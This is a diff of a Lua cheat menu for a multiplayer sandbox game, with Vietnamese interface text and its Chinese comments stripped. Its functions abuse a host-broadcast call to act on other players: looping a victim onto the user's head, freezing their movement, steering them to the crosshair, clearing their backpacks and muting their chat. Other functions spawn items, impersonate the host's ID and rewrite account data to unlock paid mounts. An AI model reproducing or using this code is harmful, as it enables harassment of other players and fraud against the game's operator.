     "ice_qicaihua_01", "140113_1", "pumpkin_fireworks2", "horse_3437",
     "horse_4506_3", "horse_4662_3","horse_4502","horse_4564_3","horse_4645_3","horse_4616_3","horse_4554_3","horse_3457","horse_4503"
@@ -1991,18 +1950,17 @@ end
 end
 function zdjr()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 举人+禁止移动功能（左边停止，右边开启并选择目标）
+
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng nhấc người\nBên phải bật và chọn mục tiêu",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng nhấc người\nBên phải bật và chọn mục tiêu", 
+    "Đóng",
+    nil, 
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止举人 =====
+        if btnType == 0 then 
+
             _G.xr_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng nhấc người")
-            
-            -- 可选：恢复所有玩家移动
+
             threadpool:work(function()
                 threadpool:wait(0.5)
                 if not _G.xr_enabled then
@@ -2013,7 +1971,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             local tdata = {}
                             tdata[1] = "player"
                             tdata[2] = "setActionAttrState"
-                            tdata[3] = {briefInfo.uin, 1, true}  -- true = 恢复移动
+                            tdata[3] = {briefInfo.uin, 1, true} 
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                             end)
@@ -2022,23 +1980,17 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     ShowGameTipsWithoutFilter("#c00ffffĐã khôi phục di chuyển cho tất cả người chơi")
                 end
             end)
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启举人 =====
+        elseif btnType == 1 then 
             _G.xr_enabled = true
-            
-            -- 检查是否在游戏中
+
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.xr_enabled = false
                 return
             end
-            
-            -- 预加载玩家列表
+
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
+
             local uin_list = GetPlayerUinList()
             
             if #uin_list == 0 then
@@ -2046,8 +1998,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 _G.xr_enabled = false
                 return
             end
-            
-            -- 构建玩家列表数据
+
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu cần nhấc",
@@ -2060,51 +2011,30 @@ GetInst("MessageBoxInterface"):dualBtnBox(
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần nhấc")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để bắt đầu nhấc người")
-            
-            -- 设置点击事件
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
-            
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
                 local targetUin = this:GetClientID()
-                
-                ---=== 白名单检查开始 ===---
+
                     if whitelist[targetUin] then
                         ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
-                        _G.xr_enabled = false  -- 停止本次
+                        _G.xr_enabled = false 
                         return
                     end
-                    ---=== 白名单检查结束 ===---
-                
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn người chơi:" .. targetUin .. ", bắt đầu liên tục nhấc người lên đầu mình")
-                
-                -- 启动举人循环
                 threadpool:work(function()
                     local loopCount = 0
-                    
                     while _G.xr_enabled do
                         loopCount = loopCount + 1
-                        
-                        -- ===== 举人功能：传送到头上 =====
                         local myX, myY, myZ = CurMainPlayer:getPosition(0, 0, 0)
                         local target_x, target_y, target_z = myX / 100, myY / 100 + 4, myZ / 100
-                        
                         local tdata1 = {
                             [1] = "player",
                             [2] = "setPosition",
@@ -2113,34 +2043,23 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata1) 
                         end)
-                        -- =================================
-                        
-                        -- ===== 禁止移动功能 =====
                         local tdata2 = {}
                         tdata2[1] = "player"
                         tdata2[2] = "setActionAttrState"
-                        tdata2[3] = {targetUin, 1, false}  -- false = 禁止移动
+                        tdata2[3] = {targetUin, 1, false}  
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata2) 
                         end)
-                        -- =======================
-                        
-                        -- 每10次显示一次提示
-                       
-                        
-                        threadpool:wait(0.01)  -- 0.01秒执行一次（非常快）
+                        threadpool:wait(0.01) 
                     end
                     
                     ShowGameTipsWithoutFilter("#cFF0000Vòng lặp nhấc người đã kết thúc")
                 end)
             end
-            -- ====================
         end
     end
 )
 end
-
--- 人物改血
 function rwgx()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2162,8 +2081,6 @@ function rwgx()
         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata2)
     end)
 end
-
--- 召唤坐骑
 function zhzq()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2174,8 +2091,6 @@ function zhzq()
         CurMainPlayer:summonAccountHorse(value)
     end)
 end
-
--- 玩家大小
 function wjdx()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2197,8 +2112,6 @@ function wjdx()
         end, "Kích thước người chơi")
     end)
 end
-
--- 玩家生命
 function wjsm()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2226,8 +2139,6 @@ function wjsm()
         end, "Sinh lực người chơi")
     end)
 end
-
--- 玩家攻击力
 function wjgjl()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2249,8 +2160,6 @@ function wjgjl()
         end, "Sức tấn công người chơi")
     end)
 end
-
--- 自定大小
 function zddx()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2264,19 +2173,14 @@ function zddx()
         ShowGameTips("Đã đặt kích thước tùy chỉnh:" .. value, 3)
     end)
 end
-
--- id取物
 function bbqw()
     GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
-
--- 左边：ID取物 | 右边：编辑器取物
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái lấy vật phẩm bằng ID\nBên phải lấy từ kho vật phẩm",  -- 消息内容
-    "Xác nhận",                   -- 标题
-    nil,                          -- 图标
+    "Bên trái lấy vật phẩm bằng ID\nBên phải lấy từ kho vật phẩm", 
+    "Xác nhận", 
+    nil, 
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：ID取物
-            -- ===== ID取物 =====
+        if btnType == 0 then 
             ShowTextInputSafe(function(text)
                 if #text == 0 then 
                     ShowGameTipsWithoutFilter("Nội dung nhập không được để trống")
@@ -2285,8 +2189,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 
                 local uin = AccountManager:getUin()
                 local itemId, itemCount
-                
-                -- 尝试解析逗号分隔的格式，例如 "123,64"
                 local commaPos = string.find(text, ",")
                 if commaPos then
                     local parts = {}
@@ -2296,7 +2198,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     itemId = tonumber(parts[1]) or 0
                     itemCount = tonumber(parts[2]) or 64
                 else
-                    -- 纯数字，当作物品ID，数量默认为64
                     itemId = tonumber(text) or 0
                     itemCount = 64
                 end
@@ -2305,8 +2206,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     ShowGameTipsWithoutFilter("ID vật phẩm không hợp lệ")
                     return
                 end
-                
-                -- 发送添加物品广播
+
                 local tdata = {
                     [1] = "backpack",
                     [2] = "addItem",
@@ -2315,10 +2215,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
                 ShowGameTipsWithoutFilter(string.format("Thêm vật phẩm: %d Số lượng: %d", itemId, itemCount))
             end, "Nhập ID vật phẩm,số lượng (ví dụ 123,64)")
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：编辑器取物
-            -- ===== 编辑器取物 =====
+        elseif btnType == 1 then 
             threadpool:work(function()
                 local isInGame = ClientCurGame:isInGame()
                 if isInGame then
@@ -2344,13 +2241,11 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     ShowGameTipsWithoutFilter("Chưa vào bản đồ, không thể sử dụng")
                 end
             end)
-            -- ====================
         end
     end
 )
 end
 
--- 武器皮肤
 function wqpf()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2366,7 +2261,6 @@ function wqpf()
     end)
 end
 
--- 召唤宠物
 function zhcw()
     ShowTextInputSafe(function(text)
         local value = tonumber(text)
@@ -2415,56 +2309,43 @@ end
         
         
 function jqms()
-    -- 观战目标设置功能（左边停止并恢复，右边开启并设置观战目标）
+
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái tắt\nBên phải bật\nPhải tắt trước khi rời phòng",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái tắt\nBên phải bật\nPhải tắt trước khi rời phòng",
+    "Đóng",  
+    nil,   
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止并恢复
-            -- ===== 停止观战循环 =====
+        if btnType == 0 then 
             _G.spectate_loop_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Vòng lặp đã dừng")
-            
-            -- 恢复自己的迷你号
             if CurMainPlayer then
                 local myUin = AccountManager:getUin()
                 CurMainPlayer:setUin(myUin)
                 ShowGameTipsWithoutFilter("Đã tắt")
             end
-            -- =========================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启并设置
-            -- ===== 开启观战循环 =====
+
+        elseif btnType == 1 then 
             _G.spectate_loop_enabled = true
             ShowGameTipsWithoutFilter("#c00ffffĐã bật")
-            
-            -- 启动观战循环
+
             threadpool:work(function()
                 while _G.spectate_loop_enabled do
-                    -- 显示战斗准备界面
+
                     getglobal("BattlePrepareFrame"):Show()
                     getglobal("BattlePrepareFrameStartGame"):Show()
                     getglobal("BattlePrepareFrameTips"):SetText("Chế độ trước trận")
-                    
-                    -- 设置观战目标为迷你号1000
+
                     CurMainPlayer:setUin(ClientCurGame:getHostUin())
-                    
-                    -- 等待0.1秒
+
                     threadpool:wait(0.1)
                 end
             end)
-            -- =========================
+
         end
     end
 )
 end
-
-
--- ==================== 简单功能函数 ====================
-
-
 
 function jzgj()
     local tdata = {
@@ -2585,7 +2466,7 @@ end
 function wjsb()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
+
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2618,7 +2499,7 @@ end
 function jbwj()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
+
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2636,37 +2517,28 @@ function jbwj()
 end
 
 function kjzq()
--- 解锁坐骑（使用提供的坐骑ID列表）
--- 获取玩家账户数据
+
 local accountData = AccountManager:getAccountData().Account
 
--- 获取BillDataSvr
 local BillDataSvr = accountData.BillDataSvr
 
--- 坐骑ID列表
 local horseIds = {
     3437,3496,4532,4587,4566,4624,4502,3459,4520,4561,3440,4595,3245
 }
 
--- 设置解锁坐骑数量
 BillDataSvr.UnlockRiderInfoNum = #horseIds
 
--- 创建新的解锁坐骑信息表
 local newRiderInfo = {}
 
--- 遍历坐骑ID列表，为每个ID创建坐骑信息
 for i, horseId in ipairs(horseIds) do
     newRiderInfo[i] = {
-        RiderID = horseId,    -- 使用列表中的坐骑ID
-        RiderLevel = 1,       -- 坐骑等级设为1
-        -- 如果有其他必要字段，可以在这里添加
+        RiderID = horseId, 
+        RiderLevel = 1, 
     }
 end
 
--- 替换原有的坐骑信息
 BillDataSvr.UnlockRiderInfo = newRiderInfo
 
--- 也可以修改leveldb中的数据（如果需要）
 if accountData.leveldb then
     local leveldbRiderInfo = {}
     for _, horseId in ipairs(horseIds) do
@@ -2684,7 +2556,6 @@ end
 
 function bfyx()
 
--- 获取玩家当前位置
 local x, y, z = CurMainPlayer:getPosition(0, 0, 0)
 local new_x = x / 100
 local new_y = y / 100
@@ -2763,7 +2634,7 @@ function qcbf()
         [3] = { uin }
     }
     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-    ShowGameTipsWithoutFilter("#c00ff00[Moon] Đã xóa toàn bộ buff!")
+    ShowGameTipsWithoutFilter("#c00ff00[vcminh] Đã xóa toàn bộ buff!")
 end
 
 
@@ -2776,7 +2647,6 @@ for dx = -1, 1 do
 
 ShowPlayerList(function(uin)
 if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2800,7 +2670,6 @@ end
 function jzyd()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2820,7 +2689,6 @@ end
 function gbqx()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2843,7 +2711,6 @@ end
 function wjxz()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2863,7 +2730,6 @@ end
 function tjbf()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2883,7 +2749,6 @@ end
 function qcwj()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2917,7 +2782,6 @@ end
 function ddjt()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -2969,7 +2833,6 @@ end
 function qkwjbb()
     ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -3025,7 +2888,6 @@ end
 function zdcsrl()
     ShowPlayerList(function(uin)
         local uin_ = uin
-        -- 这里可以添加权限判断
         -- AccountManager.cluster.buddysvr.route('gm.kick', uin_);
     end, "Dịch chuyển một người")
 end
@@ -3157,52 +3019,45 @@ for i = 1, size do
        end
      end
 	end
-
--- ==================== 复杂功能函数 ====================
 function fsjg()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 炸图模拟器功能（左边停止，右边开启）
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng laser\nBên phải bật laser",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng laser\nBên phải bật laser", 
+    "Đóng",  
+    nil,   
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
+        if btnType == 0 then  
             _G.ztmn_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Laser đã dừng")
             
-        elseif btnType == 1 then  -- 右边按钮：开启
+        elseif btnType == 1 then 
             _G.ztmn_enabled = true
             ShowGameTipsWithoutFilter("#c00ffffLaser đã bật - từ mọi hướng")
-            
-            -- 启动炸图循环
+
             threadpool:work(function()
                 while _G.ztmn_enabled do
-                    -- 获取自己当前位置
+
                     local my_x, my_y, my_z = CurMainPlayer:getPosition(0, 0, 0)
                     local center_x = my_x / 100
                     local center_y = my_y / 100
                     local center_z = my_z / 100
-                    
-                    -- 向四面八方发射（8个方向）
+
                     for angle = 0, 315, 45 do  -- 0°, 45°, 90°, 135°, 180°, 225°, 270°, 315°
-                        local rad = math.rad(angle)  -- 角度转弧度
-                        
-                        -- 计算目标位置（距离50-100格）
+                        local rad = math.rad(angle) 
+
                         local distance = math.random(50, 100)
                         local target_x = center_x + math.cos(rad) * distance
                         local target_z = center_z + math.sin(rad) * distance
                         local target_y = center_y
-                        
-                        -- 发射投掷物（从自己位置射向目标）
+
                         local tdata = {
                             [1] = "world",
                             [2] = "spawnProjectile",
                             [3] = {
                                 AccountManager:getUin(),
-                                15509,  -- 火龙果ID
-                                center_x, center_y + 2, center_z,  -- 发射位置（自己位置稍微抬高）
-                                target_x, target_y, target_z,       -- 目标位置
+                                15509,  
+                                center_x, center_y + 2, center_z, 
+                                target_x, target_y, target_z, 
                                 500
                             }
                         }
@@ -3212,7 +3067,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         end)
                     end
                     
-                    threadpool:wait(0.2)  -- 0.2秒发射一轮
+                    threadpool:wait(0.2) 
                 end
             end)
         end
@@ -3267,27 +3122,22 @@ end
 
 function zxkz()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 控位+禁止移动功能（左边停止，右边开启并选择目标）
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng điều khiển vị trí\nBên phải bật và chọn mục tiêu",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng điều khiển vị trí\nBên phải bật và chọn mục tiêu",  
+    "Đóng",    
+    nil,    
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止控位 =====
+        if btnType == 0 then  
             _G.control_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng điều khiển vị trí")
-            
-            -- ===== 恢复所有被控玩家的移动 =====
             threadpool:work(function()
                 threadpool:wait(0.1)
-                -- 这里需要记录被控的玩家UIN，简单起见先遍历所有玩家
                 local uin_list = GetPlayerUinList()
                 for _, uin in ipairs(uin_list) do
                     local moveTdata = {
                         [1] = "actor",
                         [2] = "setActionAttrState",
-                        [3] = { uin, _G.PLAYERATTR.ENABLE_MOVE, true }  -- true = 恢复移动
+                        [3] = { uin, _G.PLAYERATTR.ENABLE_MOVE, true } 
                     }
                     pcall(function() 
                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, moveTdata) 
@@ -3295,23 +3145,18 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 end
                 ShowGameTipsWithoutFilter("#c00ffffĐã khôi phục di chuyển cho tất cả người chơi")
             end)
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启控位 =====
+
+        elseif btnType == 1 then 
             _G.control_enabled = true
-            
-            -- 检查是否在游戏中
+
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.control_enabled = false
                 return
             end
-            
-            -- 预加载玩家列表
+
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
+
             local uin_list = GetPlayerUinList()
             
             if #uin_list <= 1 then
@@ -3319,8 +3164,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 _G.control_enabled = false
                 return
             end
-            
-            -- 构建玩家列表数据
+
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu điều khiển vị trí",
@@ -3333,66 +3177,55 @@ GetInst("MessageBoxInterface"):dualBtnBox(
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
+
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần điều khiển vị trí")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để bắt đầu điều khiển vị trí")
-            
-            -- 设置点击事件
+
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
+
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
             
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
+
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
+
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
+
                 local targetUin = this:GetClientID()
-                
-                ---=== 白名单检查开始 ===---
+
                 if whitelist and whitelist[targetUin] then
                     ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
                     _G.control_enabled = false
                     return
                 end
-                ---=== 白名单检查结束 ===---
-                
-                -- ===== 禁止目标玩家移动 =====
+
                 local moveTdata = {
                     [1] = "actor",
                     [2] = "setActionAttrState",
-                    [3] = { targetUin, _G.PLAYERATTR.ENABLE_MOVE, false }  -- false = 禁止移动
+                    [3] = { targetUin, _G.PLAYERATTR.ENABLE_MOVE, false }  
                 }
                 pcall(function() 
                     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, moveTdata) 
                 end)
-                -- ============================
-                
+
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn mục tiêu:" .. targetUin .. ", bắt đầu vòng lặp điều khiển vị trí (tâm ngắm chỉ đâu, người đó sẽ tới đó; đã cấm di chuyển)")
-                
-                -- 启动控位循环
+
                 threadpool:work(function()
                     local loopCount = 0
                     local myUin = AccountManager:getUin()
                     
                     while _G.control_enabled do
                         loopCount = loopCount + 1
-                        
-                        -- 获取自己的准心位置
+
                         InitGameAPI()
                         GameVmTriggerInit()
                         local ret, aimX, aimY, aimZ = GameVM.Player:getAimPos(myUin)
                         
                         if ret == ErrorCode.OK then
-                            -- 将目标玩家传送到准心位置
+
                             local posTdata = {
                                 [1] = "player",
                                 [2] = "setPosition",
@@ -3401,8 +3234,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, posTdata) 
                             end)
-                            
-                            -- 每50次重新确认禁止移动（防止被恢复）
+
                             if loopCount % 50 == 0 then
                                 local moveTdata = {
                                     [1] = "actor",
@@ -3413,8 +3245,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                                     ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, moveTdata) 
                                 end)
                             end
-                            
-                            -- 每100次显示一次提示
                             if loopCount % 100 == 0 then
                                 ShowGameTipsWithoutFilter("#cFFAA00Đang điều khiển vị trí... Mục tiêu:" .. targetUin .. " Vị trí:" .. string.format("%.1f,%.1f,%.1f", aimX, aimY, aimZ))
                             end
@@ -3423,23 +3253,18 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                                 ShowGameTipsWithoutFilter("#cFF0000Không thể lấy vị trí tâm ngắm")
                             end
                         end
-                        
-                        -- 极速更新
-                        threadpool:wait(0.01)  -- 每0.01秒更新一次
+
+                        threadpool:wait(0.01)  
                     end
                     
                     ShowGameTipsWithoutFilter("#cFF0000Vòng lặp điều khiển vị trí đã kết thúc")
                 end)
             end
-            -- ====================
+
         end
     end
 )
 end
-                    
-
-
-
 function dtms()
     ShowPlayerList(function(uin)
         threadpool:work(function()
@@ -3461,18 +3286,16 @@ end
 
 function kzyd()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 速度控制功能（左边停止，右边开启并选择目标）
+
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng điều khiển tốc độ\nBên phải bật và chọn mục tiêu",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng điều khiển tốc độ\nBên phải bật và chọn mục tiêu", 
+    "Đóng",  
+    nil,    
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止速度控制 =====
+        if btnType == 0 then 
             _G.sd_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng điều khiển tốc độ")
-            
-            -- 恢复所有玩家速度
+
             threadpool:work(function()
                 threadpool:wait(0.5)
                 if not _G.sd_enabled then
@@ -3483,7 +3306,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             local tdata = {}
                             tdata[1] = "actor"
                             tdata[2] = "appendSpeed"
-                            tdata[3] = {briefInfo.uin, 0, 0, 0}  -- 0,0,0 = 停止移动
+                            tdata[3] = {briefInfo.uin, 0, 0, 0}  
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                             end)
@@ -3492,23 +3315,17 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     ShowGameTipsWithoutFilter("#c00ffffĐã khôi phục tốc độ cho tất cả người chơi")
                 end
             end)
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启速度控制 =====
+        elseif btnType == 1 then 
             _G.sd_enabled = true
-            
-            -- 检查是否在游戏中
+
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.sd_enabled = false
                 return
             end
-            
-            -- 预加载玩家列表
+
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
+
             local uin_list = GetPlayerUinList()
             
             if #uin_list == 0 then
@@ -3516,8 +3333,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 _G.sd_enabled = false
                 return
             end
-            
-            -- 构建玩家列表数据
+
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu điều khiển tốc độ",
@@ -3530,68 +3346,52 @@ GetInst("MessageBoxInterface"):dualBtnBox(
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
+
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần điều khiển tốc độ")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để bắt đầu điều khiển")
-            
-            -- 设置点击事件
+
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
+
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
             
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
+
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
+
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
+
                 local targetUin = this:GetClientID()
-                ---=== 白名单检查开始 ===---
+
                     if whitelist[targetUin] then
                         ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
-                        _G.sd_enabled = false  -- 停止本次
+                        _G.sd_enabled = false  
                         return
                     end
-                    ---=== 白名单检查结束 ===---
-                
+
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn người chơi:" .. targetUin .. ", bắt đầu vòng lặp điều khiển tốc độ")
-                
-                -- 启动速度控制循环
+
                 threadpool:work(function()
                     local loopCount = 0
                     
                     while _G.sd_enabled do
                         loopCount = loopCount + 1
-                        
-                        -- ===== 速度控制代码 =====
-                        -- 参数说明：{uin, x速度, y速度, z速度}
-                        -- 设置0,0,0可以让玩家无法移动
+
                         local tdata = {}
                         tdata[1] = "actor"
                         tdata[2] = "appendSpeed"
-                        tdata[3] = {targetUin, 1, 0, 1}  -- 停止移动
+                        tdata[3] = {targetUin, 1, 0, 1}  
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                         end)
-                        -- =======================
-                        
-                        -- 每10次显示一次提示
-                        
-                        
-                        threadpool:wait(0.1)  -- 0.1秒执行一次
+                        threadpool:wait(0.1)  
                     end
                     
                     ShowGameTipsWithoutFilter("#cFF0000Vòng lặp điều khiển tốc độ đã kết thúc")
                 end)
             end
-            -- ====================
         end
     end
 )
@@ -3600,34 +3400,29 @@ end
 
 function jywj()
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 修改玩家名字功能（选择目标后立即修改）
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái hủy\nBên phải chọn mục tiêu để cấm chat",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
